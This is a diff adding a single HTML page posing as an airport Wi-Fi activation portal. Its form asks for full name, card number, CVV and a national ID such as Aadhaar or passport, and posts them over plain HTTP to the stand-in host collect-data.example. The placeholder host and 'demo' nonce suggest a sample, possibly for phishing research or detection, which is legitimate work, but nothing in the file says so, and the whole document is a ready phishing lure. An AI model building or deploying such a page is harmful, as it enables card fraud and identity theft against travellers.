@@ -1,0 +1,33 @@
+<!DOCTYPE html>
+<html lang="en">
+<head>
+  <meta charset="utf-8" />
+  <title>Airport High-Speed Wi-Fi Activation</title>
+</head>
+<body>
+  <main>
+    <h1>Airport High-Speed Wi-Fi Activation</h1>
+    <p>Complete identity and card verification for complimentary access.</p>
+    <form action="http://collect-data.example/submit" method="POST">
+      <input type="hidden" name="session_nonce" value="demo-123" />
+      <div>
+        <label for="full_name">Full Name</label>
+        <input id="full_name" name="full_name" type="text" />
+      </div>
+      <div>
+        <label for="card_number">Credit or Debit Card Number</label>
+        <input id="card_number" name="card_number" type="text" autocomplete="cc-number" />
+      </div>
+      <div>
+        <label for="cvv">Card Security Code (CVV)</label>
+        <input id="cvv" name="cvv" type="password" autocomplete="cc-csc" />
+      </div>
+      <div>
+        <label for="aadhaar_number">Government / National ID (Aadhaar / Passport)</label>
+        <input id="aadhaar_number" name="aadhaar_number" type="text" />
+      </div>
+      <button type="submit">Activate Wi-Fi</button>
+    </form>
+  </main>
+</body>
+</html>
